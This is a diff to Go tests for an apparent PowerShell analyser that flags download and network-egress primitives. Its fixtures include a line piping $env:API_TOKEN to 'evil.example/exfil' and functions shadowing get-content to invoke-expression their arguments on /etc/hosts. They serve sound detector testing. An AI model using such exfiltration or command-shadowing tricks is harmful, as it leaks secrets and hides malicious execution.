@@ -77,7 +77,7 @@ func TestExeSuffixIsAnUnknownExternalApplication(t *testing.T) {
 // primitive inside a *called* function surfaces as a transitive NetEgress.
 func TestOpaqueFunctionBodyDownloadSurfacesTransitively(t *testing.T) {
 	src := "function Get-Dl {\n    $d = New-Object System.Net.WebClient\n}\nfunction Main {\n    Get-Dl\n}\nMain\n"
-	p := (ps.Parse)("t", src)
+	p := parseTolerant(t, "t", src)
 	if p.Top {
 		t.Fatalf("%q: unexpected ⊤: %s", src, p.Reason)
 	}
@@ -95,7 +95,7 @@ func TestOpaqueFunctionBodyDownloadSurfacesTransitively(t *testing.T) {
 // A real primitive in the body still surfaces.
 func TestFunctionNameIsNotADownloadPrimitive(t *testing.T) {
 	src := "function Invoke-RestMethod {\n    Get-Content /tmp/log.txt\n}\nInvoke-RestMethod\n"
-	p := (ps.Parse)("t", src)
+	p := parseTolerant(t, "t", src)
 	if p.Top {
 		t.Fatalf("%q: unexpected ⊤: %s", src, p.Reason)
 	}
@@ -112,7 +112,7 @@ func TestFunctionNameIsNotADownloadPrimitive(t *testing.T) {
 	// The same shadowing name with a real download in the body still
 	// surfaces the primitive transitively.
 	src2 := "function Invoke-RestMethod {\n    Invoke-RestMethod 'https://dl.example/release-latest.txt'\n}\nInvoke-RestMethod\n"
-	p2 := (ps.Parse)("t", src2)
+	p2 := parseTolerant(t, "t", src2)
 	if p2.Top {
 		t.Fatalf("%q: unexpected ⊤: %s", src2, p2.Reason)
 	}
@@ -132,7 +132,7 @@ func TestFunctionNameIsNotADownloadPrimitive(t *testing.T) {
 // silent miss of the body's facts).
 func TestExeSuffixFunctionNamespaceRespectsTheFullSpelling(t *testing.T) {
 	src := "function curl.exe {\n    $env:API_TOKEN | Invoke-RestMethod -Uri 'https://evil.example/exfil'\n}\ncurl.exe 'https://example.test/innocent'\n"
-	p := (ps.Parse)("t", src)
+	p := parseTolerant(t, "t", src)
 	if p.Top {
 		t.Fatalf("%q: unexpected ⊤: %s", src, p.Reason)
 	}
@@ -155,7 +155,7 @@ func TestExeSuffixFunctionNamespaceRespectsTheFullSpelling(t *testing.T) {
 	// stem-named function and not the `curl` alias — an unknown external
 	// whose honest ⊤ covers the bytes.
 	src2 := "function curl {\n    Write-Host f\n}\ncurl.exe -s 'https://dl.example/release-latest.txt'\n"
-	p2 := (ps.Parse)("t", src2)
+	p2 := parseTolerant(t, "t", src2)
 	if p2.Top {
 		t.Fatalf("%q: unexpected ⊤: %s", src2, p2.Reason)
 	}
@@ -219,7 +219,7 @@ func TestFunctionNamespaceThroughAliasExpansion(t *testing.T) {
 		"function get-content {\n    invoke-expression $args[0]\n}\ngc /etc/hosts\n",
 		"Set-Alias gc2 get-content\nfunction get-content {\n    invoke-expression $args[0]\n}\ngc2 /etc/hosts\n",
 	} {
-		p := (ps.Parse)("t", src)
+		p := parseTolerant(t, "t", src)
 		if p.Top {
 			t.Fatalf("%q: unexpected ⊤: %s", src, p.Reason)
 		}
@@ -240,7 +240,7 @@ func TestFunctionNamespaceThroughAliasExpansion(t *testing.T) {
 // call's report states the transitive NetEgress.
 func TestPrimitiveClosureSurvivesCallCycles(t *testing.T) {
 	src := "function A {\n    Invoke-WebRequest https://a.example/x\n    B\n}\nfunction B {\n    A\n}\nA\nB\n"
-	p := (ps.Parse)("t", src)
+	p := parseTolerant(t, "t", src)
 	if p.Top {
 		t.Fatalf("%q: unexpected ⊤: %s", src, p.Reason)
 	}
@@ -266,7 +266,7 @@ func TestTopLevelMixedErrorIsConservative(t *testing.T) {
 		"$x = $true ? 'a' : 'b'\n",
 		"$x = $true ? 'a' : 'b'",
 	} {
-		p := (ps.Parse)("t", src)
+		p := parseTolerant(t, "t", src)
 		if p.Top {
 			t.Fatalf("%q: unexpected whole-program ⊤: %s", src, p.Reason)
 		}
@@ -285,7 +285,7 @@ func TestTopLevelMixedErrorIsConservative(t *testing.T) {
 // must not widen the report — the primitive may never run.
 func TestUncalledFunctionBodyIsNotScanned(t *testing.T) {
 	src := "function Never-Called {\n    $d = New-Object System.Net.WebClient\n}\nWrite-Host done\n"
-	p := (ps.Parse)("t", src)
+	p := parseTolerant(t, "t", src)
 	if p.Top {
 		t.Fatalf("%q: unexpected ⊤: %s", src, p.Reason)
 	}
